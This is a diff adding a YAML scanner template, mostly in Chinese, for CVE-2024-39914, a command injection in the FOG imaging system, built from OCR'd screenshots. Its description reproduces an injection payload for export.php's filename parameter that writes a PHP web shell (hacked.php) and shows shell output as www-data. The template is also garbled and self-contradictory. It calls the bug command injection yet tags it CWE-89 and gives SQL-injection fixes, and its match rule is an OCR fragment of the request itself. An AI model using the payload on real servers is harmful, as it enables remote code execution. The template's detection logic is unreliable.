@@ -1,0 +1,120 @@
+Id:
+VulnIde: 'vuln-Tss-20758'
+Name: 'FOG命令注入漏洞(CVE-2024-39914)'
+CVEId: 'CVE-2024-39914'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/fog/management/hacked.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      Referer: http://192. 168. 15.5/fog/management/index.php?node=report&sub=file&f=aGLzdG9yeSByZXBvcnQ%3D
+    Remark: 'OCR 语料请求（图片识别，可能有误差）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      +?>'+>+hacked.php)&type=pdf HTTP/1.1
+TestDepth: single-domain
+Verification: unverified
+Confidence: 40
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】FOG命令注入漏洞(CVE-2024-39914)
+  【文章摘要】漏洞描述FOG是一款克隆/成像/救援套件/库存管理系统。在版本低于1.5.10.34的情况下，FOG中的packages/web/lib/fog/reportmaker.class.php文件受到命令注入漏洞的影响，该漏洞存在于/fog/management/export.php的文件名参数中...
+  【文章关键词】FOG命令注入漏洞(CVE-2024-39914)
+  
+  【复现要点（OCR 语料节选，联合文章上下文判读）】
+  --- img 1743652809936748.png ---
+  C
+  Not secure192.168.15.5/fog/management/hacked.php?0=id
+  uid=33(www-data) gid=33(www-data) groups=33(www-data)
+  Burp Suite Community Edition v2024.4.5 - Temporary Project
+  Burp Project Intruder Repeater View Help
+  Dashboard
+  Proxy
+  Repeater
+  Collaborator
+  Decoder
+  Logger
+  Extensions
+  Target
+  Intruder
+  Sequencer
+  Comparer
+  Organizer
+  Send
+  Cancel
+  Request
+  Response
+  Dreth
+  POST /fog/management/export.php?fi lename=$(echo+'<?php+echo+shell_exec($_GET [
+  +?>'+>+hacked.php)&type=pdf HTTP/1.1
+  
+  【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+  【语料来源】xsssql 图片 OCR（xsssql/aid-42581）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=142581
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: FOG命令注入漏洞(CVE-2024-39914)
+    Description: |
+      【语料描述】FOG命令注入漏洞(CVE-2024-39914)
+      【文章摘要】漏洞描述FOG是一款克隆/成像/救援套件/库存管理系统。在版本低于1.5.10.34的情况下，FOG中的packages/web/lib/fog/reportmaker.class.php文件受到命令注入漏洞的影响，该漏洞存在于/fog/management/export.php的文件名参数中...
+      【文章关键词】FOG命令注入漏洞(CVE-2024-39914)
+      
+      【复现要点（OCR 语料节选，联合文章上下文判读）】
+      --- img 1743652809936748.png ---
+      C
+      Not secure192.168.15.5/fog/management/hacked.php?0=id
+      uid=33(www-data) gid=33(www-data) groups=33(www-data)
+      Burp Suite Community Edition v2024.4.5 - Temporary Project
+      Burp Project Intruder Repeater View Help
+      Dashboard
+      Proxy
+      Repeater
+      Collaborator
+      Decoder
+      Logger
+      Extensions
+      Target
+      Intruder
+      Sequencer
+      Comparer
+      Organizer
+      Send
+      Cancel
+      Request
+      Response
+      Dreth
+      POST /fog/management/export.php?fi lename=$(echo+'<?php+echo+shell_exec($_GET [
+      +?>'+>+hacked.php)&type=pdf HTTP/1.1
+      
+      【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+      【语料来源】xsssql 图片 OCR（xsssql/aid-42581）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-42581, OCR)
+    Description: |
+      [Corpus-OCR] SQL Injection (xsssql aid-42581). Probe request and match features are recovered via OCR from corpus screenshots; OCR errors are possible, treat results as low-confidence.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
